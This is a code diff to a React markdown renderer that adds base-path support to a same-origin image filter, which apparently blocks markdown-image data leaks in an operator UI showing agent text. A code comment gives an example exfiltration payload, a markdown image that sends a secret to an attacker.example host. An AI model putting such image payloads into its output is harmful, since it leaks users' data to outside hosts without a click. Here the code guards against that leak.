@@ -6,6 +6,7 @@ import { ImageOff } from "lucide-react";
 import ReactMarkdown, { type Components, type ExtraProps } from "react-markdown";
 import remarkGfm from "remark-gfm";
 
+import { BASE_PATH, withBasePath } from "@/lib/base-path";
 import { httpHref } from "@/lib/http-href";
 
 const PreContext = createContext(false);
@@ -37,7 +38,8 @@ function MarkdownCode({ node, className, children, ...rest }: ComponentPropsWith
 // Images in agent and target text are fetched by the operator's browser as soon as
 // they render, so ![x](https://attacker.example/?d=secret) would leak data without
 // a click. Only same-origin images under /api/ and /uploads/ load.
-const IMAGE_PATH = /^\/(?:api|uploads)\//;
+// Both are the engine's own paths, so they load below /hunt: outside it, /api/ is AutoAR's API.
+const IMAGE_PATH = new RegExp(`^(?:${BASE_PATH})?/(?:api|uploads)/`);
 
 // sameOriginImageSrc returns the same-origin path to load for an image source, or
 // undefined when the image must not load. The returned value is the normalized path
@@ -62,7 +64,7 @@ export function sameOriginImageSrc(src: string | undefined, origin: string | und
   ) {
     return undefined;
   }
-  return url.pathname + url.search + url.hash;
+  return withBasePath(url.pathname) + url.search + url.hash;
 }
 
 // Tailwind-styled element overrides (no typography plugin in this project, so we
